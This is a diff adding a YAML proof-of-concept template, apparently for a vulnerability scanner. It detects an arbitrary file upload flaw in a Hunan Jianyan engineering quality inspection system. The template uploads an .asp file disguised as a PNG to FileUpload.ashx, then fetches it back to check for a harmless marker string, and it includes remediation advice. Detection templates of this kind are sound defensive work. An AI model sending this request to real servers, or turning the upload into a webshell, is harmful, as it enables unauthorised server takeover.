@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3196
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /Platform/System/FileUpload.ashx
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"file\"; filename=\"tssvrfy1.asp\"\r\nContent-Type: image/png\r\n\r\ntsstest123\r\n--TssBoundary7361\r\nContent-Disposition: form-data; name=\"target\"\r\n\r\n/Applications/SkillDevelopAndEHS/\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /Applications/SkillDevelopAndEHS/tssvrfy1.asp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 湖南建研工程质量检测系统FileUpload存在任意文件上传漏洞
+    Description: |-
+      湖南建研质量监测系统由相关政府质量监督机构、参建单位等共同参与，根据各自的职责，上网操作相应的模块，实现工程质量监督业务的统一管理。该系统存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径：file 上传 + target=/Applications/SkillDevelopAndEHS/ 表单域控制保存目录，文件保留原始文件名（原文 YsOxWxSvj1KyZow1PTsh98fdu63.asp → /Applications/SkillDevelopAndEHS/ 同名）；回读证据为正文回显标记 tsstest123。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: web.body="/Content/Theme/Standard/webSite/login.css" - 特征
+  en:
+    Name: Hnjy Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Hnjy
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/hua2qyfh2eyq7raf
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
